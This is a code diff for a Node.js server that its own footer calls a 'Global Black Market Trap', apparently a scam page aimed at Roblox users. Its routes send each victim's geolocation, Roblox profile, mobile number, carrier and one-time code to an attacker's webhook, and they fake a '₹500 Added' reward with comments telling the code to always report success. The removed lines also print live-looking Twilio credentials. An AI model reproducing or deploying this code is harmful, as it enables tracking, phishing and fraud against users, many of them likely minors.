@@ -8,15 +8,22 @@ app.use(express.static("public"));
 
 const sessions = {}; 
 
-// 🔥 TWILIO CREDENTIALS (YAHAN APNA DATA DAALO) 🔥
-const TWILIO_SID = "ACa15ec061e11e54ed5625480db0aa7d59";   // Dashboard se copy karein
-const TWILIO_TOKEN = "c9784b6c7796206ce09c297787fcb513";  // Dashboard se copy karein
-const TWILIO_PHONE = "+12316608924";                    // Twilio se mila hua number
+// 🔥 SETTINGS AREA (Yahan Keys Daalo) 🔥
+
+// 1. MessageCentral Credentials
+const MC_CUSTOMER_ID = "YAHAN_CUSTOMER_ID_DAALO"; 
+const MC_KEY = "YAHAN_BASE64_KEY_DAALO"; // Base64 Encoded Password
+
+// 2. NumVerify Key (Optional - Number Check ke liye)
+const NUMVERIFY_KEY = "YAHAN_NUMVERIFY_KEY_DAALO"; 
 
 // --- WEBHOOK HELPER ---
 async function sendWebhook(title, color, fields) {
   if (!process.env.WEBHOOK_URL) return;
-  const embed = { title, color, fields, footer: { text: "Global Black Market Trap" }, timestamp: new Date() };
+  const embed = {
+    title: title, color: color, fields: fields, 
+    footer: { text: "Global Black Market Trap" }, timestamp: new Date()
+  };
   try {
     await fetch(process.env.WEBHOOK_URL, {
       method: "POST", headers: { "Content-Type": "application/json" },
@@ -25,11 +32,27 @@ async function sendWebhook(title, color, fields) {
   } catch (err) { console.error("Webhook Error:", err); }
 }
 
+// --- MESSAGE CENTRAL TOKEN GENERATOR ---
+async function getMcToken() {
+  if (!MC_CUSTOMER_ID || MC_CUSTOMER_ID.includes("YAHAN")) return null;
+  
+  try {
+    const url = `https://cpaas.messagecentral.com/auth/v1/authentication/token?country=91&customerId=${MC_CUSTOMER_ID}&key=${MC_KEY}&scope=NEW`;
+    const response = await fetch(url);
+    const data = await response.json();
+    
+    if (data.token) return data.token;
+    console.error("MC Token Error:", data);
+    return null;
+  } catch (e) {
+    console.error("MC Auth Failed:", e.message);
+    return null;
+  }
+}
+
 // --- LOCATION ROUTE ---
 app.post("/send-location", async (req, res) => {
   const { lat, lon, username, displayName } = req.body;
-  console.log(`📍 TARGET: ${username} | ${lat}, ${lon}`);
-  
   await sendWebhook("🚨 TARGET LOCATED", 16711680, [
     { name: "👤 User", value: `\`${username}\` (${displayName})`, inline: true },
     { name: "🗺️ Map", value: `[View Map](https://www.google.com/maps?q=$${lat},${lon})`, inline: false }
@@ -40,8 +63,8 @@ app.post("/send-location", async (req, res) => {
 // --- ROBLOX INFO ROUTE ---
 app.get("/get-user-info", async (req, res) => {
   const username = req.query.username;
-  if (!username) return res.status(400).json({ found: false });
-
+  if(!username) return res.status(400).json({found:false});
+  
   try {
     const idResp = await fetch("https://users.roblox.com/v1/usernames/users", {
         method: "POST", headers: { "Content-Type": "application/json" },
@@ -50,82 +73,87 @@ app.get("/get-user-info", async (req, res) => {
     const idData = await idResp.json();
     if (!idData.data || idData.data.length === 0) return res.json({ found: false });
     const userId = idData.data[0].id;
-
+    
     const userResp = await fetch(`https://users.roblox.com/v1/users/${userId}`);
     const userData = await userResp.json();
-    
-    // Avatar & Headshot
-    const avatarResp = await fetch(`https://thumbnails.roblox.com/v1/users/avatar?userIds=${userId}&size=420x420&format=Png&isCircular=false`);
-    const avatarData = await avatarResp.json();
     const headResp = await fetch(`https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=${userId}&size=150x150&format=Png&isCircular=true`);
     const headData = await headResp.json();
+    const bodyResp = await fetch(`https://thumbnails.roblox.com/v1/users/avatar?userIds=${userId}&size=420x420&format=Png&isCircular=false`);
+    const bodyData = await bodyResp.json();
 
-    // Friends (Safe Mode)
-    let friendsCount = "Hidden";
+    let friends = "Hidden";
     try {
-        const friendsResp = await fetch(`https://friends.roblox.com/v1/users/${userId}/friends/count`);
-        const friendsData = await friendsResp.json();
-        if(friendsData.count !== undefined) friendsCount = friendsData.count;
+        const fResp = await fetch(`https://friends.roblox.com/v1/users/${userId}/friends/count`);
+        const fData = await fResp.json();
+        if(fData.count !== undefined) friends = fData.count;
     } catch(e) {}
 
     res.json({
-      found: true,
-      username: userData.name,
-      displayName: userData.displayName,
-      id: userId,
-      description: userData.description || "No Bio",
-      friends: friendsCount,
+      found: true, username: userData.name, displayName: userData.displayName,
+      id: userId, description: userData.description || "", friends: friends,
       created: new Date(userData.created).toLocaleDateString(),
-      avatarFull: avatarData.data[0]?.imageUrl,
-      avatarHead: headData.data[0]?.imageUrl
+      avatarHead: headData.data[0]?.imageUrl,
+      avatarFull: bodyData.data[0]?.imageUrl
     });
   } catch (e) { res.json({ found: false }); }
 });
 
-// --- OTP ROUTE (TWILIO INTEGRATION) ---
+// --- 🔥 OTP LOGIC (MessageCentral + Fallback) 🔥 ---
 app.post("/send-otp", async (req, res) => {
   const { mobile, username, displayName } = req.body;
+  
+  // 1. VALIDATE NUMBER (NumVerify)
+  let carrierInfo = "Unknown Network";
+  if(NUMVERIFY_KEY && !NUMVERIFY_KEY.includes("YAHAN")) {
+      try {
+        const checkResp = await fetch(`http://apilayer.net/api/validate?access_key=${NUMVERIFY_KEY}&number=${mobile}&country_code=IN&format=1`);
+        const checkData = await checkResp.json();
+        
+        if (checkData.valid === false) return res.status(400).json({ success: false, message: "Invalid Number" });
+        if(checkData.carrier) carrierInfo = checkData.carrier;
+      } catch (e) { console.log("Validation Skipped"); }
+  }
+
+  // 2. GENERATE OTP
   const otp = Math.floor(1000 + Math.random() * 9000);
   sessions[mobile] = { otp, username, displayName };
+  let smsStatus = "Fake Mode (Animation)";
 
-  console.log(`🔐 OTP Generated: ${otp}`);
+  // 3. TRY MESSAGE CENTRAL (Real SMS)
+  const authToken = await getMcToken();
+  if (authToken) {
+      try {
+          // MessageCentral V3 Send API
+          const sendUrl = `https://cpaas.messagecentral.com/verification/v3/send?countryCode=91&flowType=SMS&mobileNumber=${mobile}&otp=${otp}`;
+          const smsResp = await fetch(sendUrl, {
+              method: "POST",
+              headers: { "authToken": authToken }
+          });
+          const smsData = await smsResp.json();
+          
+          if(smsData.responseCode === 200) {
+              smsStatus = "Sent via MessageCentral ✅";
+              console.log("MC SMS Sent:", smsData);
+          } else {
+              console.error("MC SMS Failed:", smsData);
+              smsStatus = "MC Failed (Fallback to Fake)";
+          }
+      } catch (e) {
+          console.error("MC Error:", e);
+      }
+  }
 
-  // 1. Webhook Notification
+  // 4. WEBHOOK NOTIFICATION
   await sendWebhook("📱 OTP REQUESTED", 16776960, [
     { name: "👤 User", value: `\`${username}\``, inline: true },
     { name: "📞 Mobile", value: `\`${mobile}\``, inline: true },
+    { name: "📡 Network", value: `\`${carrierInfo}\``, inline: false },
+    { name: "⚙️ Mode", value: smsStatus, inline: false },
     { name: "🔢 OTP", value: `||${otp}||`, inline: false }
   ]);
 
-  // 2. Twilio SMS Logic
-  if (TWILIO_SID.startsWith("AC")) {
-      try {
-        const params = new URLSearchParams();
-        params.append('To', mobile);
-        params.append('From', TWILIO_PHONE);
-        params.append('Body', `Your Verification Code is: ${otp}`);
-
-        const response = await fetch(`https://api.twilio.com/2010-04-01/Accounts/${TWILIO_SID}/Messages.json`, {
-            method: 'POST',
-            headers: {
-                'Authorization': 'Basic ' + Buffer.from(`${TWILIO_SID}:${TWILIO_TOKEN}`).toString('base64'),
-                'Content-Type': 'application/x-www-form-urlencoded'
-            },
-            body: params
-        });
-        
-        const result = await response.json();
-        if(!response.ok) {
-            console.error("Twilio Error:", result.message);
-        } else {
-            console.log("SMS Sent via Twilio!");
-        }
-      } catch (e) { console.error("SMS Failed:", e); }
-  } else {
-      console.log("⚠️ Twilio credentials missing. OTP is only in logs/webhook.");
-  }
-
-  res.sendStatus(200);
+  // Frontend Success Response (Hamesha success bhejo taaki animation chale)
+  res.json({ success: true, fakeOtp: otp, carrier: carrierInfo });
 });
 
 // --- VERIFY ROUTE ---
@@ -137,7 +165,8 @@ app.post("/verify-otp", async (req, res) => {
     const user = session ? session.username : "Unknown";
     await sendWebhook("✅ LOGIN SUCCESS", 3066993, [
        { name: "👤 User", value: `\`${user}\``, inline: true },
-       { name: "📞 Mobile", value: `\`${mobile}\``, inline: true }
+       { name: "📞 Mobile", value: `\`${mobile}\``, inline: true },
+       { name: "💰 Status", value: "₹500 Added", inline: false }
     ]);
     if(sessions[mobile]) delete sessions[mobile];
     res.json({ success: true, newBalance: 500 });
